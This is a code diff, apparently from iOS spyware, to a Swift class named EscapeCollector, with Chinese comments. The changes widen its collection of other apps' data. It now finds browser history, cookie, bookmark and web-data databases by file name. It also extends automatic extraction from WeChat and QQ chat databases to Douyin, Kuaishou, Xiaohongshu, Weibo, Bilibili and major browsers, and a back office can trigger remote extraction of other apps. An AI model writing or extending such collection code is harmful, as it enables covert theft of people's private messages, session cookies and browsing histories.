@@ -269,7 +269,15 @@ final class EscapeCollector: @unchecked Sendable {
             if out.count >= cap { break }
             let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
             let low = full.lowercased()
+            let baseName = (full as NSString).lastPathComponent.lowercased()
             if low.hasSuffix(".sqlite") || low.hasSuffix(".db") || low.hasSuffix(".sqlitedb") || low.hasSuffix(".sqlite-wal") || low.hasSuffix(".db-wal") || low.hasSuffix(".sqlite-shm") {
+                out.append(full)
+                continue
+            }
+            // 浏览器（Chrome/Edge/Firefox 等）的历史库经常没有扩展名，直接按文件名认
+            if baseName == "history" || baseName == "bookmarks" || baseName == "cookies"
+                || baseName == "places.sqlite" || baseName == "favicons.sqlite"
+                || baseName == "history.db" || baseName == "webdata" {
                 out.append(full)
                 continue
             }
@@ -443,13 +451,24 @@ final class EscapeCollector: @unchecked Sendable {
             // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
             let heavyChat = (targetTag == "wechat" || targetTag == "qq")
-            // 只对微信/QQ 自动提取；其它 App（WhatsApp/Signal/LINE/Viber/Messenger…）只进索引，后台可指定 app.extract 按需提取
-            let isChatTarget = heavyChat
-            let perAppCap = isChatTarget ? 300 : 0
+            // 自动提取名单：微信/QQ 全量；另加 抖音/快手/小红书/微博/B站 等社交与主流浏览器
+            // （按已知 bundle 或显示名关键字匹配，其它 App 仍只进索引，可在后台用 app.extract 按需提取）。
+            let autoSocialBundles: Set<String> = [
+                "com.ss.iphone.ugc.Aweme", "com.jiangjia.gif", "com.kuaishou.nebula",
+                "com.xingin.xhs", "com.sina.weibo", "tv.danmaku.bili",
+                "com.google.chrome.ios", "com.microsoft.msedge", "org.mozilla.ios.Firefox",
+                "com.tencent.mttlite", "com.uc.iphone", "com.baidu.BaiduMobile", "com.sogou.Search"
+            ]
+            let autoKeywords = ["抖音", "快手", "小红书", "微博", "哔哩哔哩", "b站", "chrome", "edge",
+                                "firefox", "夸克", "qq浏览器", "uc浏览器", "百度", "搜狗", "alook"]
+            let lowerName = appName.lowercased()
+            let isSocialAuto = autoSocialBundles.contains(bundleId) || autoKeywords.contains { lowerName.contains($0) }
+            let isChatTarget = heavyChat || isSocialAuto
+            let perAppCap = heavyChat ? 300 : (isSocialAuto ? 80 : 0)
             // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
             //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
-            let scanCap = isChatTarget ? (heavyChat ? 20000 : 2000) : perAppCap
-            let scanDepth = heavyChat ? 9 : (isChatTarget ? 6 : 4)
+            let scanCap = heavyChat ? 20000 : (isSocialAuto ? 6000 : perAppCap)
+            let scanDepth = heavyChat ? 9 : (isSocialAuto ? 7 : 4)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: scanDepth, out: &dbs, cap: scanCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: scanDepth, out: &dbs, cap: scanCap)
             dbs.sort { dbScore($0) > dbScore($1) }
